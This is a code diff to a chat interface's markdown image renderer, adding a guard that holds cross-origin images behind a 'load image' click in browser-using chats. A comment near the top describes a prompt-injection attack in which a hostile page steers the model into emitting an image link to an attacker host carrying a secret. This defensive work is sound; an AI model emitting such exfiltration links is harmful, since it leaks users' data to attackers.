@@ -2,16 +2,20 @@ import { resolveWorkfileLink } from "./workfile-link";
 
 import {
   cloneElement,
+  createContext,
   createElement,
   isValidElement,
+  useContext,
+  useState,
   type ReactElement,
   type ReactNode,
 } from "react";
-import { FileText } from "lucide-react";
+import { FileText, ImageOff } from "lucide-react";
 import { useTranslations } from "next-intl";
 import { MessageResponse } from "@sourceweft/ui-web/components/ai-elements/message";
 import { LoadingDots } from "@sourceweft/ui-web/components/ui/loading-dots";
 import { cn } from "@sourceweft/ui-web/lib/utils";
+import { apiBaseUrl } from "../../../../../lib/api-base-url";
 import { resolveMessageAssetUrl } from "./message-assets";
 import { shouldShowPossibleEvidence } from "./message-evidence";
 import type { CitationRecord } from "./types";
@@ -27,6 +31,115 @@ const WORKFILE_TRAILING_PUNCTUATION_PATTERN = /[.,!?;:]+$/;
 // address, and not a route below a chat.
 const CHAT_PATH_PATTERN =
   /(?<![\w./-])\/dashboard\/chat\/[\w-]+(?![\w/-]|\.\w)/g;
+
+/**
+ * True inside a chat that has used (or has bound) a browser. Set by the message
+ * list; defaults off everywhere else. When on, the assistant markdown must not
+ * auto-load cross-origin images — a model fed a hostile page can be steered into
+ * emitting `![](https://attacker/leak?secret)`, and letting the browser fetch it
+ * on render is a zero-click exfiltration channel (Issue #810, I3).
+ */
+export const RemoteImageGuardContext = createContext(false);
+
+function safeOrigin(value: string | undefined, base?: string): string | null {
+  if (typeof value !== "string" || value.length === 0) return null;
+  try {
+    return new URL(value, base).origin;
+  } catch {
+    return null;
+  }
+}
+
+/**
+ * Whether a resolved image URL would reach a foreign host. Inline data/blob URLs
+ * never hit the network; same page-origin and the SourceWeft API origin (the
+ * asset proxy, `/v1/...` and artifact files all resolve there) are trusted. An
+ * unparseable or relative-only value is treated as local and never blocked.
+ */
+function isRemoteImageSrc(resolved: unknown): boolean {
+  if (typeof resolved !== "string" || resolved.length === 0) return false;
+  const lower = resolved.trimStart().toLowerCase();
+  if (lower.startsWith("data:") || lower.startsWith("blob:")) return false;
+  const pageHref =
+    typeof window !== "undefined" ? window.location.href : undefined;
+  let url: URL;
+  try {
+    url = new URL(resolved, pageHref);
+  } catch {
+    return false;
+  }
+  if (url.protocol !== "http:" && url.protocol !== "https:") return false;
+  const pageOrigin =
+    typeof window !== "undefined" ? window.location.origin : null;
+  if (pageOrigin && url.origin === pageOrigin) return false;
+  const apiOrigin = safeOrigin(apiBaseUrl, pageHref);
+  if (apiOrigin && url.origin === apiOrigin) return false;
+  return true;
+}
+
+function hostOf(resolved: unknown): string {
+  if (typeof resolved !== "string" || resolved.length === 0) return "";
+  try {
+    return new URL(
+      resolved,
+      typeof window !== "undefined" ? window.location.href : undefined,
+    ).hostname;
+  } catch {
+    return "";
+  }
+}
+
+const MARKDOWN_IMAGE_CLASS =
+  "my-3 max-h-[520px] max-w-full rounded-lg border border-border bg-muted/20 object-contain shadow-sm";
+
+/**
+ * A markdown image. In a browser chat a cross-origin image renders as an inline
+ * placeholder naming its host with a "load image" control, so the fetch happens
+ * only on the reader's click. Same-origin/SourceWeft-hosted and inline images
+ * load immediately, as does every image in a chat that never touched a browser.
+ */
+export function MarkdownImage({
+  alt,
+  className,
+  src,
+  ...props
+}: {
+  alt?: string;
+  className?: string;
+  src?: string | Blob;
+}) {
+  const block = useContext(RemoteImageGuardContext);
+  const t = useTranslations("dashboardChatCanvas");
+  const [revealed, setRevealed] = useState(false);
+  const resolved = resolveMessageAssetUrl(src);
+  const imageClassName = cn(MARKDOWN_IMAGE_CLASS, className);
+
+  if (block && !revealed && isRemoteImageSrc(resolved)) {
+    return (
+      <span className="my-3 inline-flex max-w-full flex-wrap items-center gap-2 rounded-lg border border-dashed border-border bg-muted/20 px-3 py-2 text-xs text-muted-foreground">
+        <ImageOff className="size-3.5 shrink-0" aria-hidden="true" />
+        <span className="min-w-0 break-all">
+          {t("messageResponse.remoteImageBlocked", { host: hostOf(resolved) })}
+        </span>
+        <button
+          className="shrink-0 rounded-md border border-border px-2 py-0.5 font-medium text-foreground hover:bg-muted"
+          onClick={() => setRevealed(true)}
+          type="button"
+        >
+          {t("messageResponse.loadImage")}
+        </button>
+      </span>
+    );
+  }
+
+  return createElement("img", {
+    ...props,
+    alt: alt ?? "",
+    className: imageClassName,
+    loading: "lazy",
+    src: resolved,
+  });
+}
 
 function splitCitationIds(value: string) {
   return value
@@ -441,27 +554,11 @@ export function CitationAwareMessageResponse({
       },
       textComponent({ children: nodeChildren }),
     );
-  const imageComponent = ({
-    alt,
-    className,
-    src,
-    ...props
-  }: {
+  const imageComponent = (imgProps: {
     alt?: string;
     className?: string;
     src?: string;
-  }) => {
-    return createElement("img", {
-      ...props,
-      alt: alt ?? "",
-      className: cn(
-        "my-3 max-h-[520px] max-w-full rounded-lg border border-border bg-muted/20 object-contain shadow-sm",
-        className,
-      ),
-      loading: "lazy",
-      src: resolveMessageAssetUrl(src),
-    });
-  };
+  }) => createElement(MarkdownImage, imgProps);
 
   return (
     <div className={className}>
